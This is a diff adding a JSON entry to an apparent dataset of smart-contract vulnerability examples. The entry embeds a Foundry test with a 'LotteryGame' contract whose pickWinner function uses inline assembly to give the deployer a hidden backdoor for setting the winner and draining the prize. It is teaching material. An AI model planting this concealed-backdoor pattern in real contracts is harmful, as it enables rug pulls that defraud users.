@@ -1,0 +1,21 @@
+{
+  "id": "defivuln_hidden_backdoor_in_co",
+  "slug": "hiddenbackdoori_hiddenbackdoori",
+  "vuln_type": "Hidden Backdoor In Contract",
+  "protocol_name": "Hidden Backdoor in Contract",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Smart contract vulnerability example: Hidden Backdoor in Contract",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.18;\n\nimport \"forge-std/Test.sol\";\n\n/* \nName: Hidden Backdoor in Contract:\n\nDescription:\nIn this contract, an apparently fair 'LotteryGame' contract is subtly designed to allow \na hidden privilege to the contract deployer/administrator. \nThis is achieved through the use of assembly level access to storage variables, \nwhere a referee function is designed to provide an administrative backdoor. \nThe 'pickWinner' function appears to randomly pick a winner, but in reality,\nit allows the administrator to set the winner. \nThis bypasses the usual access controls and can be used to drain the prize pool \nby an unauthorized user, acting as a type of rug pull.\n\nAn attacker can manipulate smart contracts as a backdoor by writing inline assembly. \nAny sensitive parameters can be changed at any time.\n\nScenario:\nLottery game: anyone can call pickWinner to get prize if you are lucky. \nRefers to JST contract backdoor. many rugged style's contract has similar pattern.\nLooks like theres is no setwinner function in contract, how admin can rug?\n*/\n\ncontract ContractTest is Test {\n    LotteryGame LotteryGameContract;\n\n    function testBackdoorCall() public {\n        address alice = vm.addr(1);\n        address bob = vm.addr(2);\n        LotteryGameContract = new LotteryGame();\n        console.log(\n            \"Alice performs pickWinner, of course she will not be a winner\"\n        );\n        vm.prank(alice);\n        LotteryGameContract.pickWinner(address(alice));\n        console.log(\"Prize: \", LotteryGameContract.prize());\n\n        console.log(\"Now, admin sets the winner to drain out the prize.\");\n        LotteryGameContract.pickWinner(address(bob));\n        console.log(\"Admin manipulated winner: \", LotteryGameContract.winner());\n        console.log(\"Exploit completed\");\n    }\n\n    receive() external payable {}\n}\n\ncontract LotteryGame {\n    uint256 public prize = 1000;\n    address public winner;\n    address public admin = msg.sender;\n\n    modifier safeCheck() {\n        if (msg.sender == referee()) {\n            _;\n        } else {\n            getkWinner();\n        }\n    }\n\n    function referee() internal view returns (address user) {\n        assembly {\n            // load admin value at slot 2 of storage\n            user := sload(2)\n        }\n    }\n\n    function pickWinner(address random) public safeCheck {\n        assembly {\n            // admin backddoor which can set winner address\n            sstore(1, random)\n        }\n    }\n\n    function getkWinner() public view returns (address) {\n        console.log(\"Current winner: \", winner);\n        return winner;\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/Backdoor-assembly.sol"
+  }
+}
